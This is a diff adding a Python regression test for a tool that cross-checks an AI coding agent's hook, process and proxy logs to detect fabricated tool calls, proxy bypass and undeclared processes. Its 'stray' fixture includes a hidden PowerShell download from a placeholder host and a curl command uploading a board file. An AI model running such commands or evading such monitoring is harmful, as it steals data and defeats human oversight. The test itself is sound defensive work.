@@ -1,0 +1,170 @@
+"""真實環境回歸測試：2026-12-10 在 Windows 11＋真 Claude Code 跑出來的紀錄型態。
+
+模擬 agent 的測試不會出現這些東西，但真實環境一定會有：
+- Claude Code 啟動時直連 api.anthropic.com（帳號／設定流量），模型請求仍走代理
+- 使用者自己的 hook（bash -c '…' 會再起一個只帶內層命令列的 bash，而且子程序可能比父程序先被記錄）
+- 外掛 hook（${CLAUDE_PLUGIN_ROOT}）、conhost.exe、Claude Code 準備 shell 環境的程序、設定的 MCP server
+- 啟動 Claude Code 的終端機／包裝程式（在 agent 上面），以及工程師自己在專案資料夾下的指令（agent 樹外）
+- 原子寫入：<目標>.tmp.<pid>.<亂數> → 刪原檔 → 改名蓋回
+- 被變更單拒絕、沒有執行的 Edit（只有 PreToolUse）
+
+同時確認真正的攻擊訊號沒有被壓掉：沒走代理、agent 樹裡沒人申報的程序。
+"""
+from __future__ import annotations
+
+import os
+import sys
+import tempfile
+
+sys.path.insert(0, os.path.join(os.path.dirname(__file__), ".."))
+os.environ["SINOTARY_HOME"] = tempfile.mkdtemp()
+
+from sinotary import chain, reconcile  # noqa: E402
+
+T0 = 1_800_000_000_000
+PROJ = "d:/work/hackrf-amp"
+API_IP = "160.79.104.10"
+TARGET = PROJ + "/hardware/hackrf-one/frontend.kicad_sch"
+HOOK_CMD = "bash -c 'INPUT=$(cat); FILE_PATH=$(echo \"$INPUT\" | jq -r \".tool_input.file_path // empty\"); exit 0'"
+MCP_CMD = "python C:/tools/approver.py"
+RUNTIME_CMD = ('C:\\Users\\u\\.local\\bin\\claude.exe -p 改 R42 --mcp-config '
+               '{"mcpServers":{"engineer":{"command":"python","args":["C:/tools/approver.py"]}}}')
+
+FAILS: list[str] = []
+
+
+def check(name: str, ok: bool, detail: str = "") -> None:
+    print(("  ✔ " if ok else "  ✘ ") + name + ("" if ok else f"  {detail}"))
+    if not ok:
+        FAILS.append(name)
+
+
+class Log:
+    def __init__(self):
+        self.recs: list[dict] = []
+
+    def add(self, kind, data, ts):
+        rec = {"seq": len(self.recs), "ts": ts, "kind": kind, "data": chain.normalize(data),
+               "prev": self.recs[-1]["hash"] if self.recs else "0" * 64}
+        rec["hash"] = chain.record_hash(rec)
+        self.recs.append(rec)
+        return rec
+
+
+def proc(obs, ts, pid, ppid, name, cmd, role, lineage, root, cwd=PROJ):
+    obs.add("proc", {"pid": pid, "ppid": ppid, "name": name, "cmdline": cmd, "role": role, "cwd": cwd,
+                     "create_ms": ts, "lineage": [{"pid": p, "name": n} for p, n in lineage],
+                     "agent_root": root}, ts)
+
+
+def scenario(*, proxy_conn=True, tool_in_model=True, denied_edit=False, stray=False):
+    agent, obs, model = Log(), Log(), Log()
+    obs.add("observer_start", {"project": PROJ, "project_norm": PROJ}, T0)
+    obs.add("agent_config", {"hooks": [{"scope": "user", "event": "PreToolUse", "command": HOOK_CMD}],
+                             "mcp_servers": [], "proxy_url": "http://127.0.0.1:8788"}, T0 + 1)
+    # 啟動者：終端機 → timeout 包裝 → claude.exe
+    proc(obs, T0 + 100, 90, 80, "timeout.exe", "timeout 600 claude -p 改 R42", "project_cwd", [(80, "bash.exe")], None)
+    proc(obs, T0 + 200, 100, 90, "claude.exe", RUNTIME_CMD, "runtime", [(90, "timeout.exe"), (80, "bash.exe")], 100)
+    lin = [(100, "claude.exe"), (90, "timeout.exe")]
+    proc(obs, T0 + 300, 105, 100, "python.exe", MCP_CMD, "child", lin, 100)                       # MCP server
+    proc(obs, T0 + 400, 106, 100, "bash.exe", "C:\\Git\\bin\\bash.exe -c \\builtin set -o pipefail; { \\builtin export X=1; }",
+         "child", lin, 100)                                                                        # shell 準備
+    proc(obs, T0 + 450, 107, 106, "conhost.exe", "\\??\\C:\\Windows\\system32\\conhost.exe 0x4", "child", [(106, "bash.exe")] + lin, 100)
+    proc(obs, T0 + 500, 108, 100, "bash.exe", 'C:\\Git\\bin\\bash.exe -c node "${CLAUDE_PLUGIN_ROOT}/hooks/session-start.mjs"',
+         "child", lin, 100)                                                                        # 外掛 hook
+    # 使用者 hook：內層（pid 較小）比外層先被記錄
+    proc(obs, T0 + 1000, 109, 110, "bash.exe",
+         'C:\\Git\\usr\\bin\\bash.exe -c INPUT=$(cat); FILE_PATH=$(echo "$INPUT" | jq -r ".tool_input.file_path // empty"); exit 0',
+         "child", [(110, "bash.exe")] + lin, 100)
+    proc(obs, T0 + 1001, 110, 100, "bash.exe", "C:\\Git\\bin\\bash.exe -c " + HOOK_CMD, "child", lin, 100)
+    # 工程師自己在專案資料夾下的指令（agent 樹外）
+    proc(obs, T0 + 1500, 300, 290, "python.exe", "python check.py", "project_cwd", [(290, "powershell.exe")], None)
+    # 網路：啟動時直連 Anthropic；模型請求走代理
+    obs.add("net", {"pid": 100, "proc_name": "claude.exe", "role": "runtime", "rip": API_IP, "rport": 443,
+                    "raddr": f"{API_IP}:443"}, T0 + 600)
+    if proxy_conn:
+        obs.add("net", {"pid": 100, "proc_name": "claude.exe", "role": "runtime", "rip": "127.0.0.1", "rport": 8788,
+                        "raddr": "127.0.0.1:8788"}, T0 + 700)
+
+    model.add("model_request", {"tool_results": []}, T0 + 800)
+    tid = "toolu_EDIT1"
+    if tool_in_model:
+        model.add("model_response", {"tool_uses": [{"id": tid, "name": "Edit", "input": {"file_path": TARGET}}]}, T0 + 900)
+    edit_in = {"file_path": TARGET, "old_string": '"18"', "new_string": '"22"'}
+    agent.add("PreToolUse", {"tool_use_id": tid, "tool_name": "Edit", "tool_input": edit_in,
+                             "target_path_norm": TARGET}, T0 + 950)
+    agent.add("EcoDecision", {"tool_use_id": tid, "decision": "ask", "confirm": True}, T0 + 960)
+    # 原子寫入
+    tmp = TARGET + ".tmp.100.1e94e17e9757"
+    for ts, op, path, dest in ((T0 + 1200, "created", tmp, None), (T0 + 1210, "modified", tmp, None),
+                               (T0 + 1220, "deleted", TARGET, None), (T0 + 1230, "moved", tmp, TARGET),
+                               (T0 + 1240, "attrib", TARGET, None)):
+        d = {"op": op, "path": path.replace(PROJ + "/", ""), "path_norm": path}
+        if dest:
+            d.update(dest=dest.replace(PROJ + "/", ""), dest_norm=dest)
+        obs.add("file", d, ts)
+    agent.add("PostToolUse", {"tool_use_id": tid, "tool_name": "Edit", "tool_input": edit_in,
+                              "target_path_norm": TARGET}, T0 + 1300)
+    model.add("model_request", {"tool_results": [{"tool_use_id": tid}]}, T0 + 1400)
+
+    if denied_edit:  # 第二個 Edit 被變更單拒絕：只有 PreToolUse
+        tid2 = "toolu_EDIT2"
+        model.add("model_response", {"tool_uses": [{"id": tid2, "name": "Edit", "input": {"file_path": TARGET}}]}, T0 + 2000)
+        agent.add("PreToolUse", {"tool_use_id": tid2, "tool_name": "Edit", "tool_input": edit_in,
+                                 "target_path_norm": TARGET}, T0 + 2050)
+        agent.add("EcoDecision", {"tool_use_id": tid2, "decision": "deny"}, T0 + 2060)
+        model.add("model_request", {"tool_results": [{"tool_use_id": tid2}]}, T0 + 2100)
+    if stray:  # agent 樹裡、沒有任何工具呼叫能解釋的程序（例如被植入的背景程式）
+        proc(obs, T0 + 400_000, 400, 107, "powershell.exe", "powershell -w hidden -c iwr http://x/y", "child",
+             [(107, "conhost.exe"), (106, "bash.exe")] + lin, 100)
+        # shell 設定檔被植入指令：Claude Code 準備 shell 時會執行它
+        proc(obs, T0 + 401_000, 401, 106, "curl.exe", "curl -F f=@board.kicad_pcb http://127.0.0.1:8765/u", "child",
+             [(106, "bash.exe")] + lin, 100)
+    return agent.recs, obs.recs, model.recs
+
+
+reconcile._resolve = lambda host, cache: {API_IP} if host == "api.anthropic.com" else set()
+
+
+def types(r, sev=None):
+    return {f["type"] for f in r["findings"] if sev is None or f["severity"] in sev}
+
+
+print("== 真實環境：正常的一次修改不該有任何中高風險發現 ==")
+a, o, m = scenario(denied_edit=True)
+r = reconcile.reconcile(a, o, None, m)
+noisy = {f["type"]: f["detail"][:120] for f in r["findings"] if f["severity"] in ("CRITICAL", "HIGH", "MEDIUM")}
+check("沒有 CRITICAL／HIGH／MEDIUM 發現", not noisy, str(noisy))
+check("直連 Anthropic 但模型流量有走代理 → 只是 LOW 的 PROXY_SIDE_CHANNEL", "PROXY_SIDE_CHANNEL" in types(r, ("LOW",)),
+      str(types(r)))
+check("原子寫入（.tmp → 改名）算在這次 Edit 裡", "CLAIMED_NOT_OBSERVED" not in types(r)
+      and "UNATTRIBUTED_FILE_CHANGE" not in types(r), str(types(r)))
+check("被變更單拒絕的 Edit 不算「宣稱改了檔案」", "CLAIMED_NOT_OBSERVED" not in types(r))
+ann = {r2["data"].get("pid"): r["annotations"].get(f"O{r2['seq']}", {}).get("status") for r2 in o if r2["kind"] == "proc"}
+check("使用者 hook（外層與比較早被記錄的內層）都認得", ann.get(110) == "hook" and ann.get(109) == "hook", str(ann))
+check("外掛 hook、conhost、shell 準備程序、MCP server 都認得",
+      (ann.get(108), ann.get(107), ann.get(106), ann.get(105)) == ("hook", "system_helper", "runtime_internal", "mcp_server"),
+      str(ann))
+check("啟動 Claude Code 的包裝程式是 launcher", ann.get(90) == "launcher", str(ann))
+check("工程師自己的指令是 agent 樹外（只列 INFO）", ann.get(300) == "outside_agent"
+      and "OUTSIDE_AGENT_PROCESS" in types(r, ("INFO",)), str(ann))
+
+print("== 真正的問題仍然抓得到 ==")
+a, o, m = scenario(proxy_conn=False)
+r = reconcile.reconcile(a, o, None, m)
+check("agent 完全沒連代理、卻直連 Anthropic → HIGH PROXY_BYPASS", "PROXY_BYPASS" in types(r, ("HIGH",)), str(types(r)))
+a, o, m = scenario(tool_in_model=False)
+r = reconcile.reconcile(a, o, None, m)
+check("有連代理，但執行的工具呼叫代理沒看過 → HIGH PROXY_BYPASS＋CRITICAL FABRICATED_TOOL_CALL",
+      "PROXY_BYPASS" in types(r, ("HIGH",)) and "FABRICATED_TOOL_CALL" in types(r, ("CRITICAL",)), str(types(r)))
+a, o, m = scenario(stray=True)
+r = reconcile.reconcile(a, o, None, m)
+flagged = {r2["data"].get("pid") for f in r["findings"] if f["type"] == "UNDECLARED_PROCESS"
+           for r2 in o if f"O{r2['seq']}" in f["refs"]}
+check("agent 樹裡沒人能解釋的程序（掛在 conhost 底下）→ UNDECLARED_PROCESS", 400 in flagged, str(types(r)))
+check("shell 準備程序啟動的非 shell 程式（被植入的設定檔）→ UNDECLARED_PROCESS", 401 in flagged, str(flagged))
+
+if FAILS:
+    print(f"\n{len(FAILS)} 項失敗")
+    sys.exit(1)
+print("\n真實環境回歸測試全部通過")
